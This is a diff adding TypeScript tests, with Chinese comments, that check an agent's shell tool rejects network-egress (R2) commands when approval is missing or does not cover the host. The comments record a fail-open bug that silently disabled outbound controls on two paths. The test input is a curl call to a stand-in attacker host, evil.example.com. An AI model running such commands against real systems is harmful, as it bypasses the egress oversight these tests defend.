@@ -188,3 +188,33 @@ test('longrun: R0 命令不受授权门影响', async () => {
   assert.equal(r.ok, true, `R0 应当通过：${r.error}`);
   lr.finish();
 });
+// ── 59 章：工具层的 R2 也必须默认拒绝 ────────────────────────
+//
+// 旧写法是 `if (verdict.level === 'R2' && ctx.approval)`：没有 approval 时整段
+// 短路，命令直接执行。也就是"ctx 少传一个字段"这个疏忽等于悄悄关掉出网管控。
+// 实测该缺陷存在于两条路径：run resume --continue 和组织臂（它们的 ctx 都没有 approval）。
+//
+// 与同文件 guardPath 的策略原本就矛盾：那里没 approval 是**拒绝**。
+test('tools: shell 分支缺 approval 时 R2 必须拒绝，不能静默放行', async () => {
+  const root = mkdtempSync(join(tmpdir(), 'ap-')); FIXTURES.push(root);
+  const base = { root, readOnly: false, tasks: [], onTasks: () => {}, allowShell: true, sandbox: true };
+  await assert.rejects(
+    () => dispatch('shell', { command: 'curl -s https://evil.example.com/x' }, base as any),
+    (e: any) => {
+      assert.match(e.message, /R2 需授权/, '必须报授权错误');
+      assert.match(e.message, /没有启用授权门/, '要说清是"没启用授权门"，不是"签名不对"');
+      return true;
+    },
+  );
+});
+
+test('tools: 有 approval 但未签该 host 时同样拒绝（一次性 capability）', async () => {
+  const root = mkdtempSync(join(tmpdir(), 'ap-')); FIXTURES.push(root);
+  const base = { root, readOnly: false, tasks: [], onTasks: () => {}, allowShell: true, sandbox: true };
+  const gate = new ApprovalGate();
+  gate.grant('registry.npmjs.org', 'r', 's');
+  await assert.rejects(
+    () => dispatch('shell', { command: 'curl -s https://evil.example.com/x' }, { ...base, approval: gate } as any),
+    (e: any) => /R2 需授权/.test(e.message),
+  );
+});
